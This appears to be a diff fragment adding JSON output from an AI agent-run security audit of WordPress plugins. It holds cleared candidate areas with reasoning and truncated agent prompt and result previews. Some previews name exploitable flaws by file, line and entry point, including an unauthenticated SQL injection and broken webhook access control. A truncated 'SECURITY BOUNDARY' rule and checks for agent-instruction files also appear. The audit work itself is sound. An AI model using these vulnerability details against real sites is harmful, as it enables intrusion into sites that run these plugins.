+            "why_fp": "No unserialize/maybe_unserialize anywhere. Config is stored/read as a PHP array via update_option/get_option; no attacker-supplied serialized blob is unserialized."
+          },
+          {
+            "area": "Arbitrary file upload",
+            "why_fp": "No $_FILES, wp_handle_upload, move_uploaded_file, or custom mimes handling. The plugin never accepts uploads."
+          },
+          {
+            "area": "SSRF (read-back)",
+            "why_fp": "No wp_remote_*/curl_*/fsockopen/file_get_contents('http...'). Only local manifest.json reads. plugincore.php reads $_SERVER['HTTP_HOST'] only inside a dev-mode branch gated by a .dev-server-running file (absent in release) and validated to a *.local hostname; no request is made."
+          },
+          {
+            "area": "Stored/Reflected XSS",
+            "why_fp": "Group name/color/keywords are written only via the manage_options-gated save endpoint (admin-authored) and output through esc_html()/esc_attr()/wp_kses() (post context + safecss_filter_attr for the style color). The nav-path inline script uses wp_json_encode. catch_selected_group() reads $_GET['plugin-groups'] but validates it against isset($this->groups[$sel]); only the admin-defined group name is echoed. No unauth/low-priv reflected sink."
+          },
+          {
+            "area": "Privilege escalation / core options write",
+            "why_fp": "No set_role/add_cap/wp_insert_user/wp_set_auth_cookie/wp_set_current_user. update_option is only called with fixed keys _plugin_groups_config and _plugin_groups_version (no attacker-controlled option name), so no users_can_register/default_role/admin_email tampering is reachable."
+          },
+          {
+            "area": "Bulk actions & init-hook instantiation",
+            "why_fp": "add-to-group/remove-from-group run through WP core's plugins.php bulk pipeline, which enforces the plugins-page nonce and capability before handle_bulk_actions-plugins fires. init instantiation runs for all users but only registers admin-page filters (views_plugins, all_plugins, bulk_actions-plugins, pre_current_active_plugins) that execute on the plugins screen, and admin_bar_item checks current_user_can('activate_plugins'). No unauth path reaches a sink."
+          }
+        ],
+        "notes": "Coverage of the five VDP-weighted classes on plugin-groups 3.0.0 (18 files, ~1.5k LOC PHP): SSRF — none (no wp_remote_*/curl_*; only local manifest reads; dev-mode HTTP_HOST use is file-gated and makes no request). SQLi — none (no $wpdb at all). XSS — checked every echo/wp_add_inline_script; config values are admin-authored and escaped (esc_html/esc_attr/wp_kses/wp_json_encode); the one $_GET read (plugin-groups) is validated against existing group ids. RCE — none (no eval/system/exec; includes internal or dev-only). Upload — none (no $_FILES). Also checked POI (no unserialize) and privesc/options (update_option only on fixed CONFIG_KEY/VERSION_KEY). This is fundamentally an admin-only plugin-management UI: every REST route requires manage_options (single site) or an equivalent multisite capability, and there are zero unauth/nopriv/shortcode entry points. The single reported item is a real but low-impact multisite-only horizontal authorization bug (save_sites_enabled committed before the intended main-site-only guard), confined to the plugin's own management gate and not VDP-eligible. Residual doubt: could not dynamically exercise the multisite branch in a single-site lab, but the ordering defect is clear from static reading; single-site installs are unaffected by it."
+      },
+      {
+        "slug": "redirect-404-to-home-page-custom-url",
+        "entrypoints_unauth": 1,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "template_redirect open redirect -> wp_redirect() (redirect-404-page.php:25-40, sink line 35)",
+            "why_fp": "Only unauth-reachable handler. Fires for any visitor on a 404, but uses ZERO request input: $redirect_url = get_option('rdtcp_custom_page'), $rdtcp_redirect_type = get_option('rdtcp_redirect_type'). Destination is admin-configured stored state, not attacker-controlled at request time. wp_redirect (not wp_safe_redirect) would allow an off-site redirect IF an attacker could set the option, but the only writers are the activation hook and the nonce+cap-guarded settings save. No open-redirect primitive."
+          },
+          {
+            "area": "Settings save update_option (rdtcp_custom_page(), lines 69-97, sinks 91-93)",
+            "why_fp": "Reachable only as the add_options_page render callback (manage_options enforced by WP core) and is_admin()-gated at construction. POST path has BOTH wp_verify_nonce($_POST['rdtcp_nonce'],'rdtcp_nonce_action') (line 75) and current_user_can('manage_options') (line 79) before any write. Nonce blocks CSRF. Writes only plugin-internal options (rdtcp_custom_page/rdtcp_enable/rdtcp_redirect_type) - no WP-core option like users_can_register/default_role - so no privesc/options-write escalation even for admin. Inputs sanitize_text_field()'d."
+          },
+          {
+            "area": "Unescaped echo of option into attribute (line 197: value=\\\"<?php echo $rdtcp_custom_page;?>\\\")",
+            "why_fp": "sanitize_text_field strips tags but keeps double-quotes, so attribute-breakout XSS is technically possible. But BOTH ends require manage_options: writing the option (nonce+cap save, the only write path) and viewing the settings page (options-general.php?page=rdtcp_custom_page, manage_options-gated). Pure self-XSS with no lower-privilege source or sink - an admin can already run scripts. No boundary crossing; not VDP-eligible."
+          },
+          {
+            "area": "get_pages/get_permalink loop echo (lines 180-188) and $notification_html (line 107)",
+            "why_fp": "Values are trusted (get_site_url, get_permalink, static string). No request input reaches these echoes."
+          }
+        ],
+        "notes": "SSRF: none - no wp_remote_*/curl/fsockopen/file_get_contents('http'); wp_redirect is a client 30x redirect, not a server-side fetch, and its target is a stored admin option, not request input. SQLi: none - plugin has no $wpdb usage and issues no SQL queries at all. XSS: only sink is line 197 (option echoed without esc_attr); both source (option write) and sink (settings page view) are manage_options-gated => self-XSS, not reachable by unauth/low-priv, so not eligible. RCE: none - no eval/system/exec/include/require of dynamic data, no unserialize (so no PHP Object Injection), no call_user_func on input. File upload/read/delete: none - no $_FILES, no file operations. The whole plugin is one PHP file (~100 lines of logic + CSS/HTML); no AJAX (wp_ajax*/nopriv), no admin_post, no REST route, no shortcode, no init-hook input handler. The single unauth entry point (template_redirect) consumes no request-controlled data. No CLAUDE.md/AGENTS.md/agent-instruction files present in the target. Residual doubt: low - attack surface is essentially nil. Verdict: no real, exploitable vulnerability found."
+      },
+      {
+        "findings": [],
+        "slug": "storefront-product-sharing",
+        "entrypoints_unauth": 2,
+        "cleared": [
+          {
+            "area": "update_option() at storefront-product-sharing.php:159 (_log_version_number, fired on register_activation_hook)",
+            "why_fp": "Option name is hardcoded ($this->token . '-version' = 'storefront-product-sharing-version') and value is the hardcoded $this->version ('1.0.6'). No attacker control over name or value; runs only on admin-initiated plugin activation. Not an arbitrary-option-write."
+          },
+          {
+            "area": "sps_product_sharing() output block (~lines 180-200) - Twitter/Facebook/Pinterest/Email share links",
+            "why_fp": "All dynamic values come from post/theme functions (get_the_title(), get_permalink(), wp_get_attachment_url(get_post_thumbnail_id())), not from the request. Every value is emitted through esc_url() at the sink; titles are additionally rawurlencode()'d inside the URL. No reflected/stored XSS reachable via request input."
+          },
+          {
+            "area": "sps_install_storefront_notice() admin_notices echo (~line 208)",
+            "why_fp": "Emits only hardcoded translated strings via __() plus an esc_url(wp_nonce_url(...)) install link. No user/request input reaches the echo. Also runs only in wp-admin (admin_notices) for logged-in admins viewing dashboard; not an unauth sink."
+          },
+          {
+            "area": "body_classes() filter (~line 190)",
+            "why_fp": "Appends only the static literal class 'storefront-2-3' after a version_compare on a global; no attacker-controlled data enters the classes array."
+          }
+        ],
+        "notes": "Full manual review of the entire plugin (single file, 250 lines + CSS/SCSS/.pot/readme, no other PHP). The plugin is display-only. Entry points: only two init hooks (sps_load_plugin_textdomain -> load_plugin_textdomain; sps_setup -> registers wp_enqueue_scripts, woocommerce_after_single_product_summary display hook, body_class filter, admin_notices, all gated on the Storefront theme being active). NO wp_ajax_/wp_ajax_nopriv_, NO admin_post_/admin_post_nopriv_, NO register_rest_route, NO add_shortcode, NO forms. grep for $_GET/$_POST/$_REQUEST/$_COOKIE/$_SERVER/$_FILES/php://input/getallheaders returned ZERO hits -- the plugin never reads any request input, so no attacker-controlled taint source exists to reach any sink. Five-class coverage: (1) SQLi - no $wpdb usage, no queries at all: 0 candidates. (2) SSRF - no curl_*/wp_remote_*/file_get_contents on URLs; the only external references are static wp_enqueue_style CDN/local asset URLs: 0 candidates. (3) XSS - all frontend output escaped with esc_url() and data sourced from post/theme functions not request; admin notice is hardcoded strings: 0 candidates. (4) RCE/POI - no unserialize/maybe_unserialize, no eval/system/exec, no include/require of dynamic paths, no bundled gadget library: 0 candidates. (5) File upload/delete/read - no $_FILES, no wp_handle_upload/move_uploaded_file/unlink/fopen/fwrite: 0 candidates. Privilege/options: the sole update_option is a hardcoded name+value on activation. No residual doubt: this plugin has no request-reachable attack surface. Nothing to confirm dynamically. Result: no findings."
+      },
+      {
+        "slug": "tinywp-mobile-detect",
+        "entrypoints_unauth": 0,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "User-Agent / HTTP headers into preg_match (Mobile_Detect::match, line 1466)",
+            "why_fp": "Attacker-controlled UA is the SUBJECT of preg_match, not the pattern; the regex is always a hardcoded internal device rule. No pattern injection. prepareUserAgent() truncates to 500 chars mitigating ReDoS; regexes are static and vetted. UA is never echoed/stored/queried, so no XSS/SQLi/log-inject path."
+          },
+          {
+            "area": "wp_is_mobile add_filter hooks (mobile-detect.php:29,31)",
+            "why_fp": "Passive boolean filter run at plugin load on every request; returns __return_true/__return_false only. Consumes no request handler input, produces no output, reaches no sink. Not a handler entry point."
+          },
+          {
+            "area": "Two bundled Mobile_Detect library copies (inc/TinyWP_Mobile_Detect.php, inc/TinyWP_MobileDetect.php)",
+            "why_fp": "Files are byte-identical except the class name (diff shows only line 218). Standard serbanghita/Mobile-Detect 2.8.41. Full sink scan (eval/system/exec/create_function/unserialize/include-var/$wpdb/wp_remote/curl/file_get_contents/update_option/echo) returns zero matches."
+          }
+        ],
+        "notes": "Coverage of five VDP classes. SSRF: no outbound HTTP stack anywhere (no wp_remote/wp_safe_remote/curl/fsockopen/file_get_contents) - not present, not just 0 candidates. SQLi: no $wpdb and no SQL of any kind - not present. XSS: plugin emits no output at all; the User-Agent is consumed only as a preg_match subject and is never echoed/returned to the client - not present. RCE: no eval/system/exec/passthru/shell_exec/proc_open/create_function/assert and no dynamic include/require; no unserialize of request data so no POI gadget path - not present. File upload/delete/read: no $_FILES and no filesystem operations - not present. Also checked privesc/options-write/auth-bypass/BAC: zero request handlers (no AJAX/REST/shortcode/admin_post/nopriv/init) and zero privileged sinks (no update_option/set_role/wp_set_auth_cookie/wp_insert_user). grep confirms NO use of $_GET/$_POST/$_REQUEST/$_COOKIE/$_FILES/$_SESSION anywhere; the only attacker input is HTTP headers feeding boolean device detection. Residual doubt: only a theoretical UA-based ReDoS, mitigated by the 500-char substr truncation in prepareUserAgent() and static vetted library regexes - blind DoS, out of scope and not VDP-eligible. No dynamic verification needed; nothing reachable to confirm."
+      },
+      {
+        "findings": [],
+        "slug": "wp-job-manager-companies",
+        "entrypoints_unauth": 4,
+        "cleared": [
+          {
+            "area": "page_title() line 327/337 — reflected `company` query var into <title> (reflected XSS candidate)",
+            "why_fp": "Input passes through sanitize_text_field(urldecode(...)) then esc_html($company) before output in text/title context. Double-escaped; esc_html encodes < > & \" ' — no XSS. Unauth reachable via ?company= but not exploitable."
+          },
+          {
+            "area": "posts_filter() line 175 — urldecode(get_query_var('company')) into WP_Query meta_query['value'] (SQLi candidate)",
+            "why_fp": "Value flows only into WP_Meta_Query, which builds a $wpdb->prepare()-parameterized statement. urldecode does not reintroduce injection through a parameterized bind. Not reflected to output either. No SQLi."
+          },
+          {
+            "area": "build_company_archive() line 235 — $wpdb->get_col() raw SQL (SQLi candidate)",
+            "why_fp": "The query is 100% static string (SELECT _company_name meta_value for published job_listing posts). No user input concatenated anywhere. Safe."
+          },
+          {
+            "area": "build_company_archive() line 272 + company_url() — output of _company_name post meta (stored XSS candidate via attacker-submitted job company name)",
+            "why_fp": "Company name is emitted through esc_attr($company_name) for text and through company_url() which applies sanitize_text_field + rawurlencode + esc_url. Both output contexts escaped. No stored XSS."
+          },
+          {
+            "area": "template_loader() line 148 — company query var drives locate_template() (LFI/template-injection candidate)",
+            "why_fp": "Only an existence check on the query var; template names are hardcoded arrays ('single-company.php'/'404.php'/'taxonomy-*.php') passed to locate_template with no user-controlled path component. No file-path injection."
+          }
+        ],
+        "notes": "Whole plugin is a single 355-line read-only file (v1.8, hardened). No AJAX (wp_ajax*/nopriv), no REST routes, no admin_post, no init-hook request handlers, no nonce/CSRF-writable actions — it registers only a public shortcode plus query_vars/rewrite/pre_get_posts/pre_get_document_title/template_redirect filters. Sole attacker-controlled input is the unauth-reachable `company` query var (?company= or /company/X/). SQLi: checked — the one raw query (get_col, line 235) is fully static; the only user-input query path is WP_Query meta_query which is $wpdb->prepare-parameterized. Not vulnerable. XSS: checked — the single reflected sink (page_title, line 337) is sanitize_text_field+esc_html; stored company-name output (lines 272/308) is esc_attr/esc_url. Not vulnerable. RCE: checked — no eval/system/exec/unserialize/maybe_unserialize and no dynamic include/require (locate_template uses hardcoded names). None. SSRF: checked — no curl_*/wp_remote_*/fsockopen/file_get_contents('http…'); no outbound HTTP at all. None. File upload/delete/read: checked — no $_FILES/move_uploaded_file/wp_handle_upload/unlink/fopen. None. Also no update_option, no set_role/add_cap/wp_insert_user/wp_set_auth_cookie, no direct $_GET/$_POST/$_REQUEST/$_SERVER/$_COOKIE access anywhere. No CLAUDE.md/AGENTS.md/agent-instruction files in the plugin. Residual doubt: none material — the attack surface is minimal and every user-input flow is escaped or parameterized. This is the patched release; nothing exploitable remains. findings=[] is an honest 0-candidate result after reading 100% of the code, not an unreviewed pass."
+      },
+      {
+        "findings": [],
+        "slug": "yada-wiki",
+        "entrypoints_unauth": 3,
+        "cleared": [
+          {
+            "area": "wp_ajax_yada_wiki_suggest -> yada_wiki_suggest_callback (inc/functions-admin.php:124-164) — SQLi",
+            "why_fp": "$_REQUEST['term'] is wrapped as \"%\".$term.\"%\" then passed as a %s placeholder to $wpdb->prepare() with post_type/post_status also bound as %s. prepare() escapes it, so no injection. Handler is auth-only (no nopriv registration) and gated by check_ajax_referer('ywcheck','security') with die=true. The 'ywcheck' nonce is minted only in yada_wiki_admin (admin_enqueue_scripts) behind current_user_can('edit_posts') and only on wiki edit screens, so it is not exposed to unauth/subscriber users — no nonce-inversion value, and the query is safe regardless."
+          },
+          {
+            "area": "get_yada_wiki_index_pages SQL (inc/functions-public.php:245-257)",
+            "why_fp": "The raw $wpdb->get_results query is fully static (only $wpdb->posts table name interpolated); no shortcode attribute reaches it. $columns is only used for HTML column layout and is forced to int-ish via is_numeric() check, never entering SQL."
+          },
+          {
+            "area": "Public shortcodes yadawiki / yadawikitoc / yadawiki-index (inc/functions-public.php) — XSS",
+            "why_fp": "Every shortcode attribute (link/show/anchor/show_toc/category/order/type/columns) is passed through sanitize_text_field(); anchor is further preg_replace'd to [A-Za-z0-9._:-]. Attributes originate from post content authored by edit_posts users, not from unauth request input. Front-end output does echo $post->post_title unescaped, but titles from contributors are kses-filtered on save (no unfiltered_html), and higher roles already have unfiltered_html by WP's trust model — not a plugin-introduced defect."
+          },
+          {
+            "area": "Settings slug field render (inc/functions-settings.php:161) — stored XSS",
+            "why_fp": "echo $option is unescaped and register_setting('pluginPage','yada_wiki_settings') has no sanitize_callback, so a raw value persists and reflects. But writing yada_wiki_settings requires manage_options (submenu under options-general, saved via core options.php), and the field's client-side JS restricts input to lowercase letters. Admin-only self-XSS with no privilege boundary crossed — not VDP-eligible."
+          },
+          {
+            "area": "Widget form/output (inc/functions-widgets.php:44,51,57,228) — XSS",
+            "why_fp": "Widget title/category/num_posts are echoed with minimal escaping in the admin widget form, but WP_Widget instances are created/updated only by edit_theme_options (admin) users; update() applies strip_tags. Admin-only, no unauth or low-priv reach."
+          },
+          {
+            "area": "extract() calls (functions-public.php:12,124,214; functions-widgets.php:91,255)",
+            "why_fp": "extract() is applied to shortcode_atts() output (key set fixed by the defaults array, so no arbitrary variable creation) and to $args (the theme-supplied sidebar before/after markup), not to any request superglobal — no variable-injection primitive."
+          },
+          {
+            "area": "$_GET['post'] / $_POST['post_ID'] / $_GET['post_type'] (inc/functions-admin.php:22-39)",
+            "why_fp": "Used only to derive $typenow (post type) for deciding whether to enqueue the TinyMCE editor buttons; whole block is behind current_user_can('edit_posts') and reaches no sink (get_post() lookup + sanitize_text_field). No SQLi/XSS/IDOR consequence."
+          },
+          {
+            "area": "SSRF / RCE / file upload / arbitrary file read-delete / POI",
+            "why_fp": "Full-tree grep found zero occurrences of wp_remote_*/curl_*/fsockopen, eval/system/exec/assert/create_function, unserialize, move_uploaded_file/file_put_contents/fopen/unlink/readfile, and no $_FILES usage. None of these classes have any sink present in the plugin."
+          }
+        ],
+        "notes": "Coverage across the five VDP classes for Yada Wiki 3.6 (all 8 PHP files read in full + whole-tree grep sweep for sinks and superglobals): SSRF — 0 candidates, no wp_remote_*/curl/fsockopen anywhere (looked, none). SQLi — 2 SQL sites examined and cleared: the suggest AJAX uses $wpdb->prepare() with %s (magic-quotes irrelevant since prepared), and get_yada_wiki_index_pages is a static query with no user input; no ORDER BY/LIMIT/identifier concatenation of request data. XSS — shortcode attrs sanitize_text_field'd; residual unescaped echo of post_title/settings-slug/widget fields are all author-or-admin-gated (kses on save for low-priv, manage_options for settings) so not a privilege-crossing defect. RCE/POI — no unserialize, no dynamic include/eval, no callable-from-input; the singleton even blocks __wakeup — none. File upload/read/delete — no $_FILES and no filesystem sinks at all. Only two request-driven flows exist (functions-admin.php: $typenow derivation, and the prepared suggest query) and both are edit_posts-gated. Entry points reachable by unauth users are limited to the 3 public-rendering shortcodes, whose inputs are author-controlled rather than visitor-controlled. Residual doubt: low. This is the security-hardening release (3.6 added save-time shortcode kses; 3.2.2 added the AJAX nonce); no unauth or low-priv exploitable vulnerability found. No dynamic verification warranted — findings=[]."
+      }
+    ]
+  },
+  "workflowProgress": [
+    {
+      "type": "workflow_phase",
+      "index": 1,
+      "title": "Review"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 1,
+      "label": "review:shipment-tracker-for-woocommerce",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "aad0a9af3d51594b9",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787030991620,
+      "queuedAt": 1787030989548,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "shipment-tracker-for-woocommerce",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/shipment-tracker-for-woocommerce\n\n⛔ SECURITY BOUNDARY: Th…",
+      "lastProgressAt": 1787031507767,
+      "tokens": 166417,
+      "toolCalls": 37,
+      "durationMs": 516146,
+      "resultPreview": "{\"slug\":\"shipment-tracker-for-woocommerce\",\"entrypoints_unauth\":28,\"findings\":[{\"vuln_class\":\"bac_B\",\"file\":\"includes/shipping_providers/shiprocket.php\",\"line\":302,\"entry\":\"unauth\",\"entry_point\":\"REST POST /wp-json/bt-sync-shipment-tracking-shiprocket/v1.0.0/webhook_receiver (and sibling provider webhooks)\",\"sink\":\"Bt_Sync_Shipment_Tracking_Shipment_Model::save_tracking() -> update_order_meta + do…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 2,
+      "label": "review:block-for-font-awesome",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a2f8ec1f2068759fc",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787030991895,
+      "queuedAt": 1787030989548,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "block-for-font-awesome",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/block-for-font-awesome\n\n⛔ SECURITY BOUNDARY: The plugin s…",
+      "lastProgressAt": 1787031146169,
+      "tokens": 84120,
+      "toolCalls": 8,
+      "durationMs": 154272,
+      "resultPreview": "{\"slug\":\"block-for-font-awesome\",\"entrypoints_unauth\":2,\"findings\":[],\"cleared\":[{\"area\":\"Settings save / update_option of core-ish flags (block-for-font-awesome.php:258-285)\",\"why_fp\":\"The whole POST handler lives inside getbutterfly_fa_build_admin_page, which is only registered via add_options_page(... 'manage_options' ...), AND the write branch is additionally guarded by wp_verify_nonce('save_f…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 3,
+      "label": "review:youtube-playlist-player",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a91b388bb85633385",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787030991677,
+      "queuedAt": 1787030989548,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "youtube-playlist-player",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/youtube-playlist-player\n\n⛔ SECURITY BOUNDARY: The plugin …",
+      "lastProgressAt": 1787031123439,
+      "tokens": 84728,
+      "toolCalls": 7,
+      "durationMs": 131762,
+      "resultPreview": "{\"findings\":[],\"slug\":\"youtube-playlist-player\",\"entrypoints_unauth\":0,\"cleared\":[{\"area\":\"SSRF via yt_feed shortcode -> ytpp_get_channel_videos() wp_remote_get (functions.php:144)\",\"why_fp\":\"Destination host is HARDCODED to https://www.googleapis.com/youtube/v3/search. Attacker (shortcode author) controls only the channelId query param, URL-encoded via add_query_arg. No control over scheme/host/p…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 4,
+      "label": "review:import-external-attachments",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "af6edb92b39f9b34e",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787030991655,
+      "queuedAt": 1787030989548,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "import-external-attachments",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/import-external-attachments\n\n⛔ SECURITY BOUNDARY: The plu…",
+      "lastProgressAt": 1787031199154,
+      "tokens": 80907,
+      "toolCalls": 5,
+      "durationMs": 207499,
+      "resultPreview": "{\"slug\":\"import-external-attachments\",\"entrypoints_unauth\":0,\"findings\":[{\"vuln_class\":\"bac_B\",\"file\":\"platforms/wordpress/plugins/import-external-attachments/ajax.php\",\"line\":52,\"entry\":\"subscriber\",\"entry_point\":\"wp_ajax_external_image_import_all_ajax\",\"sink\":\"external_image_import_images() -> wp_update_post (import-external-attachments.php:214) + download_url (import-external-attachments.php:23…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 5,
+      "label": "review:waka-bulk-page",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a3ae5b323aa8dfe2f",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787030991957,
+      "queuedAt": 1787030989548,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "waka-bulk-page",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/waka-bulk-page\n\n⛔ SECURITY BOUNDARY: The plugin source is…",
+      "lastProgressAt": 1787031108177,
+      "tokens": 75140,
+      "toolCalls": 8,
+      "durationMs": 116220,
+      "resultPreview": "{\"findings\":[],\"slug\":\"waka-bulk-page\",\"entrypoints_unauth\":0,\"cleared\":[{\"area\":\"Reflected XSS in $message_ko error notice (class-waka-bulk-page-admin.php:172, echoed at ~line 195)\",\"why_fp\":\"$page['name'] from $_POST['wbp-page'][$id]['name'] is concatenated into __() and echoed unescaped when wp_insert_post() returns 0. But reaching it requires manage_options (add_pages_page cap gate + explicit …"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 6,
+      "label": "review:beautiful-taxonomy-filters",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a76e0d6fc889330b5",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787030993126,
+      "queuedAt": 1787030989548,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "Five-class coverage: SQLi -> CONFIRMED unauth SQLi via sele…",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/beautiful-taxonomy-filters\n\n⛔ SECURITY BOUNDARY: The plug…",
+      "lastProgressAt": 1787031262547,
+      "tokens": 95912,
+      "toolCalls": 13,
+      "durationMs": 269421,
+      "resultPreview": "{\"findings\":[{\"vuln_class\":\"unauth_sqli\",\"file\":\"public/class-beautiful-taxonomy-filters-public.php\",\"line\":320,\"entry\":\"unauth\",\"entry_point\":\"wp_ajax_nopriv_update_filters_callback (admin-ajax.php action=update_filters_callback)\",\"sink\":\"$sql_joins[] raw interpolation of $taxonomy into SQL identifier, executed by $wpdb->get_results($sql) at line 368\",\"summary\":\"Unauthenticated SQL injection: att…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 7,
+      "label": "review:thesis-openhook",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "ad4610fb7ecb22757",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031111814,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "thesis-openhook",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/thesis-openhook\n\n⛔ SECURITY BOUNDARY: The plugin source i…",
+      "lastProgressAt": 1787031405830,
+      "tokens": 113901,
+      "toolCalls": 17,
+      "durationMs": 294015,
+      "resultPreview": "{\"slug\":\"thesis-openhook\",\"entrypoints_unauth\":8,\"findings\":[{\"vuln_class\":\"csrf_to_write\",\"file\":\"inc/admin.php\",\"line\":309,\"entry\":\"authed_admin\",\"entry_point\":\"generate_general_page (options-general.php?page=openhook&tab=general)\",\"sink\":\"delete_options('current')/delete_options('legacy')/import_old_options()/import_k2_hook_up_options() via update_option/delete_option\",\"summary\":\"The OpenHook '…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 8,
+      "label": "review:woocommerce-extra-fee-option",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a5deaff8b6d520aef",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031127568,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "woocommerce-extra-fee-option",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/woocommerce-extra-fee-option\n\n⛔ SECURITY BOUNDARY: The pl…",
+      "lastProgressAt": 1787031273946,
+      "tokens": 79730,
+      "toolCalls": 5,
+      "durationMs": 146377,
+      "resultPreview": "{\"slug\":\"woocommerce-extra-fee-option\",\"entrypoints_unauth\":0,\"findings\":[{\"vuln_class\":\"reflected_xss\",\"file\":\"wc-extra-fee-option.php\",\"line\":217,\"entry\":\"unauth\",\"entry_point\":\"admin settings page settings_page_extra_fee_option (submenu page-slug wc-extra-fee-option)\",\"sink\":\"echo $actionurl into <form action=\\\"...\\\"> where $actionurl = $_SERVER['REQUEST_URI'] (set line 207)\",\"summary\":\"$_SERVE…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 9,
+      "label": "review:acf-clone-repeater",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
+      "agentId": "a6ebc9751778b4435",
+      "agentType": "general-purpose",
+      "model": "claude-opus-4-8",
+      "state": "done",
+      "startedAt": 1787031149621,
+      "queuedAt": 1787030989549,
+      "attempt": 1,
+      "lastToolName": "StructuredOutput",
+      "lastToolSummary": "acf-clone-repeater",
+      "promptPreview": "You are engine1 — the PRIMARY manual code reviewer in an AUTHORIZED local WordPress vulnerability-research lab. All targets are public wordpress.org releases installed only in a private Docker lab. Your job: find real, exploitable vulnerabilities in ONE plugin and report them structured.\n\nTARGET PLUGIN DIRECTORY: platforms/wordpress/plugins/acf-clone-repeater\n\n⛔ SECURITY BOUNDARY: The plugin sourc…",
+      "lastProgressAt": 1787031196190,
+      "tokens": 61276,
+      "toolCalls": 4,
+      "durationMs": 46569,
+      "resultPreview": "{\"slug\":\"acf-clone-repeater\",\"entrypoints_unauth\":0,\"findings\":[],\"cleared\":[{\"area\":\"acf/input/admin_head hook -> acf_clone_repeater_admin_head()\",\"why_fp\":\"Only registered hook in the plugin. It is an ACF-Pro admin-side action that fires solely while rendering ACF field-input UI in wp-admin (requires a privileged admin/editor context, not unauth-reachable). The callback emits a fixed <style> CSS…"
+    },
+    {
+      "type": "workflow_agent",
+      "index": 10,
+      "label": "review:acf-image-mapping-hotspots",
+      "phaseIndex": 1,
+      "phaseTitle": "Review",
